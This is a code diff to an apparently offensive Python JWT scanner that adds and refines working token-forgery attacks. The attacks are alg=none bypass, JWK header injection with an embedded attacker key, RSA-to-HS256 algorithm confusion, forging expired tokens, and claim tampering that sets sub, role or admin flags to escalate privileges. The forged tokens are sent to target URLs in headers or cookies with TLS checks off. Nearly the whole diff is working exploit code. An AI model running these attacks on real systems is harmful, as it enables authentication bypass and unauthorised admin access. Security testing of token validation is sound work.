@@ -69,15 +69,16 @@ def _forge_jwt_none(payload: dict) -> str:
     return f"{h}.{p}."
 
 
-def _forge_jwt_hs256(payload: dict, secret: str, header_extra: dict = None) -> str:
-    """Create JWT signed with HS256 and given secret."""
+def _forge_jwt_hs256(payload: dict, secret, header_extra: dict = None) -> str:
+    """Create JWT signed with HS256 and given secret (str or bytes)."""
     header = {"alg": "HS256", "typ": "JWT"}
     if header_extra:
         header.update(header_extra)
     h = _b64url_encode(json.dumps(header, separators=(',', ':')).encode())
     p = _b64url_encode(json.dumps(payload, separators=(',', ':')).encode())
     signing_input = f"{h}.{p}".encode()
-    sig = hmac.new(secret.encode(), signing_input, hashlib.sha256).digest()
+    key_bytes = secret if isinstance(secret, bytes) else secret.encode()
+    sig = hmac.new(key_bytes, signing_input, hashlib.sha256).digest()
     s = _b64url_encode(sig)
     return f"{h}.{p}.{s}"
 
@@ -171,13 +172,19 @@ class JWTScanner:
             if jku_result:
                 results.append(jku_result)
 
-            # Test 7: Actual RSA→HS256 confusion (forge with fetched public key)
-            if header.get("alg", "").startswith("RS"):
-                rsa_confusion = await self._test_rsa_hs256_forge(
-                    url, session, jwt_token, header, payload
-                )
-                if rsa_confusion:
-                    results.append(rsa_confusion)
+            # Test 7: JWK header injection
+            jwk_result = await self._test_jwk_header_injection(
+                url, session, jwt_token, payload
+            )
+            if jwk_result:
+                results.append(jwk_result)
+
+            # Test 8: Sub/iss claim tampering
+            claim_result = await self._test_claim_tampering(
+                url, session, jwt_token, header, payload
+            )
+            if claim_result:
+                results.append(claim_result)
 
         return results
 
@@ -236,18 +243,20 @@ class JWTScanner:
             forge_status, forge_len = await self._send_with_token(url, session, forged)
 
             if base_status and forge_status:
-                # If forged token gets same or better response than original
-                if (forge_status < 400 and 
-                    (base_status >= 400 or abs(forge_len - base_len) < base_len * 0.5)):
-                    return JWTResult(
-                        url=url,
-                        vulnerable=True,
-                        technique=f"JWT none algorithm bypass (alg={alg_val})",
-                        original_token=original_token[:50] + "...",
-                        forged_token=forged[:50] + "...",
-                        confidence=0.85,
-                        details="Server accepts unsigned JWT tokens",
-                    )
+                # If forged token gets authenticated response
+                if forge_status < 400:
+                    # Must also check the response is meaningfully similar (not a generic error page)
+                    len_ratio = forge_len / max(base_len, 1)
+                    if base_status >= 400 or (0.5 < len_ratio < 2.0 and forge_len > 50):
+                        return JWTResult(
+                            url=url,
+                            vulnerable=True,
+                            technique=f"JWT none algorithm bypass (alg={alg_val})",
+                            original_token=original_token[:50] + "...",
+                            forged_token=forged[:50] + "...",
+                            confidence=0.85,
+                            details="Server accepts unsigned JWT tokens",
+                        )
 
         return None
 
@@ -294,40 +303,11 @@ class JWTScanner:
                                    payload: dict) -> Optional[JWTResult]:
         """Test RS256→HS256 algorithm confusion.
         
-        If server uses RS256, try signing with HS256 using the public key.
-        This only works if we can find the public key.
+        Fetches the JWKS public key and attempts to sign with HS256
+        using the public key material as the HMAC secret.
         """
-        # Try to find JWKS endpoint
-        parsed = urlparse(url)
-        jwks_paths = [
-            "/.well-known/jwks.json",
-            "/jwks.json",
-            "/.well-known/openid-configuration",
-            "/oauth/discovery/keys",
-        ]
-
-        for path in jwks_paths:
-            jwks_url = f"{parsed.scheme}://{parsed.netloc}{path}"
-            try:
-                async with self.semaphore:
-                    async with session.get(
-                        jwks_url, ssl=False, proxy=self.proxy,
-                        timeout=aiohttp.ClientTimeout(total=5)
-                    ) as resp:
-                        if resp.status == 200:
-                            body = await resp.text(errors="ignore")
-                            if '"keys"' in body or '"kty"' in body:
-                                return JWTResult(
-                                    url=url,
-                                    vulnerable=False,
-                                    technique="JWT JWKS endpoint exposed",
-                                    confidence=0.50,
-                                    details=f"JWKS at {jwks_url} — alg confusion may be possible",
-                                )
-            except Exception:
-                continue
-
-        return None
+        # Delegate to the full RSA→HS256 forge test
+        return await self._test_rsa_hs256_forge(url, session, original_token, header, payload)
 
     async def _test_kid_injection(self, url: str, session: aiohttp.ClientSession,
                                    original_token: str, header: dict,
@@ -373,36 +353,55 @@ class JWTScanner:
         """Test if server accepts expired tokens (exp not validated)."""
         if "exp" not in payload:
             return None
-        
-        # Check if token is already expired
-        if payload["exp"] > time.time():
-            return None  # Token not expired yet, can't test
-        
-        # If we got here, token IS expired — test if server still accepts it
-        status, _ = await self._send_with_token(url, session, original_token)
+
+        now = int(time.time())
+        # If token is already expired, test it directly
+        if payload["exp"] <= now:
+            status, _ = await self._send_with_token(url, session, original_token)
+            if status and status < 400:
+                return JWTResult(
+                    url=url, vulnerable=True,
+                    technique="JWT expired token accepted",
+                    original_token=original_token[:50] + "...",
+                    confidence=0.70,
+                    details=f"Token expired at {payload['exp']} but still accepted (now={now})",
+                )
+            return None
+
+        # Token not expired yet — forge one with past exp using weak secret or none-alg
+        forged_payload = payload.copy()
+        forged_payload["exp"] = now - 86400  # Expired 24h ago
+
+        # Try alg=none with expired exp
+        forged_none = _forge_jwt_none(forged_payload)
+        status, _ = await self._send_with_token(url, session, forged_none)
         if status and status < 400:
             return JWTResult(
-                url=url,
-                vulnerable=True,
-                technique="JWT expired token accepted",
+                url=url, vulnerable=True,
+                technique="JWT expired token + none alg accepted",
                 original_token=original_token[:50] + "...",
-                confidence=0.70,
-                details=f"Token expired at {payload['exp']} but still accepted",
+                forged_token=forged_none[:50] + "...",
+                confidence=0.85,
+                details=f"Forged token with exp={forged_payload['exp']} (past) accepted",
             )
 
         return None
 
     async def _send_with_token(self, url: str, session: aiohttp.ClientSession,
-                                token: str) -> Tuple[Optional[int], int]:
-        """Send request with JWT token in Authorization header. Returns (status, body_len)."""
+                                token: str, cookie_name: str = None) -> Tuple[Optional[int], int]:
+        """Send request with JWT token in Authorization header (or cookie). Returns (status, body_len)."""
         headers = {
             "User-Agent": self.user_agent,
-            "Authorization": f"Bearer {token}",
         }
+        cookies = None
+        if cookie_name:
+            cookies = {cookie_name: token}
+        else:
+            headers["Authorization"] = f"Bearer {token}"
         try:
             async with self.semaphore:
                 async with session.get(
-                    url, headers=headers, ssl=False,
+                    url, headers=headers, cookies=cookies, ssl=False,
                     allow_redirects=True, proxy=self.proxy,
                     timeout=aiohttp.ClientTimeout(total=self.timeout)
                 ) as resp:
@@ -410,6 +409,108 @@ class JWTScanner:
                     return resp.status, len(body)
         except Exception:
             return None, 0
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v5.0 ENHANCED: JWK HEADER INJECTION
+    # ═══════════════════════════════════════════════════════════════
+
+    async def _test_jwk_header_injection(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str, payload: dict,
+    ) -> Optional[JWTResult]:
+        """Test JWK header injection — embed attacker's key directly in JWT header.
+        
+        If the server trusts the 'jwk' claim in the JWT header to verify
+        the signature, an attacker can embed their own key and self-sign.
+        """
+        # Generate a known HS256 key and embed it as a JWK in the header
+        attacker_secret = "madydork_jwk_test_key_12345"
+        # Simplified JWK for HS256 (oct type)
+        jwk_key = {
+            "kty": "oct",
+            "k": _b64url_encode(attacker_secret.encode()),
+            "alg": "HS256",
+        }
+
+        forged_payload = payload.copy()
+        forged_payload["exp"] = int(time.time()) + 3600
+        if "role" in forged_payload:
+            forged_payload["role"] = "admin"
+
+        forged = _forge_jwt_hs256(
+            forged_payload, attacker_secret,
+            header_extra={"jwk": jwk_key}
+        )
+
+        base_status, base_len = await self._send_with_token(url, session, original_token)
+        forge_status, forge_len = await self._send_with_token(url, session, forged)
+
+        if forge_status and forge_status < 400:
+            return JWTResult(
+                url=url, vulnerable=True,
+                technique="JWT jwk header injection",
+                original_token=original_token[:50] + "...",
+                forged_token=forged[:50] + "...",
+                confidence=0.90,
+                details="Server trusts embedded JWK in token header — self-signed token accepted",
+            )
+        return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v5.0 ENHANCED: SUB/ISS CLAIM TAMPERING
+    # ═══════════════════════════════════════════════════════════════
+
+    async def _test_claim_tampering(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str, header: dict, payload: dict,
+    ) -> Optional[JWTResult]:
+        """Test if modifying claims (sub, role, iss) is accepted.
+        
+        Uses alg=none since if the server doesn't validate the signature,
+        claim changes can escalate privileges.
+        """
+        base_status, base_len = await self._send_with_token(url, session, original_token)
+        if not base_status:
+            return None
+
+        tamperings = []
+        if "sub" in payload:
+            t = payload.copy()
+            t["sub"] = "admin"
+            t["exp"] = int(time.time()) + 3600
+            tamperings.append(("sub→admin", t))
+        if "role" in payload:
+            t = payload.copy()
+            t["role"] = "admin"
+            t["exp"] = int(time.time()) + 3600
+            tamperings.append(("role→admin", t))
+        if "is_admin" in payload or "admin" in payload:
+            t = payload.copy()
+            t["is_admin"] = True
+            t["admin"] = True
+            t["exp"] = int(time.time()) + 3600
+            tamperings.append(("admin=true", t))
+        # Always try adding admin claim even if not present
+        if not tamperings:
+            t = payload.copy()
+            t["role"] = "admin"
+            t["admin"] = True
+            t["exp"] = int(time.time()) + 3600
+            tamperings.append(("inject admin claims", t))
+
+        for desc, tampered_payload in tamperings:
+            forged = _forge_jwt_none(tampered_payload)
+            forge_status, forge_len = await self._send_with_token(url, session, forged)
+            if forge_status and forge_status < 400:
+                return JWTResult(
+                    url=url, vulnerable=True,
+                    technique=f"JWT claim tampering ({desc})",
+                    original_token=original_token[:50] + "...",
+                    forged_token=forged[:50] + "...",
+                    confidence=0.80,
+                    details=f"Tampered claims accepted: {desc}",
+                )
+        return None
 
     # ═══════════════════════════════════════════════════════════════
     #   v5.0 ENHANCED: jku/x5u HEADER SPOOFING
